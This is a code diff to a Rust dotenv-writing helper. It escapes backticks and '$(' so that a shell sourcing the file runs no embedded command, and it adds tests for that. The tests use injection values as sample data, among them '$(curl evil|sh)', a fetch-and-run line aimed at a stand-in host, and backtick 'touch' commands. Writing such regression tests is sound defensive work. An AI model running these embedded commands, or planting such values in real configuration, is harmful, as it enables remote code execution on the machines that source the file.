@@ -147,18 +147,26 @@ pub fn key_of(line: &str) -> Option<String> {
 }
 
 /// A value as dotenv needs it: bare when it's simple, double-quoted when it
-/// has spaces, `#`, quotes or `$` (so `${OTHER}` still expands where the
-/// reader expands it). Line breaks and other control characters are
-/// dropped: the file holds one value per line.
+/// has spaces, `#`, quotes, backticks or `$` (so `${OTHER}` still expands
+/// where the reader expands it). A shell that sources the file runs no
+/// command from it: backticks and `$(` are escaped. Line breaks and other
+/// control characters are dropped: the file holds one value per line.
 pub fn quoted(value: &str) -> String {
     let value: String = value
         .chars()
         .filter(|&c| c == '\t' || (c >= ' ' && c != '\u{7F}'))
         .collect();
-    if !value.contains([' ', '\t', '#', '"', '\'', '$', '\\']) {
+    if !value.contains([' ', '\t', '#', '"', '\'', '$', '\\', '`']) {
         return value;
     }
-    format!("\"{}\"", value.replace('\\', "\\\\").replace('"', "\\\""))
+    format!(
+        "\"{}\"",
+        value
+            .replace('\\', "\\\\")
+            .replace('"', "\\\"")
+            .replace('`', "\\`")
+            .replace("$(", "\\$(")
+    )
 }
 
 /// `interia-upgrade` to `interia_upgrade`; anything but letters, digits
@@ -354,10 +362,33 @@ APP_URL=http://localhost:8100
             "left for the reader to expand"
         );
         assert_eq!(quoted("a\nb=1\r"), "ab=1", "one value per line");
+        assert_eq!(quoted("a`id`"), "\"a\\`id\\`\"");
+        assert_eq!(quoted("$(curl evil|sh)"), "\"\\$(curl evil|sh)\"");
         assert_eq!(quoted(""), "");
         assert_eq!(key_of("  export  KEY = value").as_deref(), Some("KEY"));
         assert_eq!(key_of("# KEY=value"), None);
         assert_eq!(underscored("feat-search.ui"), "feat_search_ui");
+    }
+
+    /// A settings value that holds a command: sourced by a shell, it's the
+    /// value, and nothing runs.
+    #[cfg(unix)]
+    #[test]
+    fn a_value_sourced_by_a_shell_runs_nothing() {
+        let dir = tempfile::tempdir().unwrap();
+        let value = "a $(touch RAN1) `touch RAN2` ${HOME:+b}";
+        std::fs::write(dir.path().join("values"), format!("X={}\n", quoted(value))).unwrap();
+        let output = std::process::Command::new("sh")
+            .args(["-c", ". ./values; printf %s \"$X\""])
+            .current_dir(dir.path())
+            .output()
+            .unwrap();
+        assert!(!dir.path().join("RAN1").exists() && !dir.path().join("RAN2").exists());
+        assert_eq!(
+            String::from_utf8_lossy(&output.stdout),
+            "a $(touch RAN1) `touch RAN2` b",
+            "the settings' own ${{NAME}} still expands"
+        );
     }
 
     /// A branch from a remote names the task folder, and so `{task}`.
